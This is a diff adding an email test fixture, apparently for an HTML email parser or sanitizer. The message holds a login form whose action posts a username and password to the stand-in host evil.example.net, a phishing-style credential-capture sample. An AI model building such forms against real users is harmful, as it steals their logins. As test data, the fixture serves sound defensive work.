@@ -1,0 +1,14 @@
+From: Sender Person <sender@example.com>
+To: you@work.test
+Subject: C34 form
+Date: Tue, 22 Dec 2026 08:46:00 +0100
+Message-ID: <c34@corpus.example>
+MIME-Version: 1.0
+Content-Type: text/html; charset=utf-8
+Content-Transfer-Encoding: quoted-printable
+
+<form action=3D"https://evil.example.net/post" method=3D"post"><p>Please lo=
+g in:</p><input type=3D"text" name=3D"u" value=3D"prefilled"><input type=3D=
+"password"><input type=3D"submit" value=3D"Sign in"><button>Press me</butto=
+n><select><option>opt one</option></select><textarea>textarea content</text=
+area></form><p>after form</p>
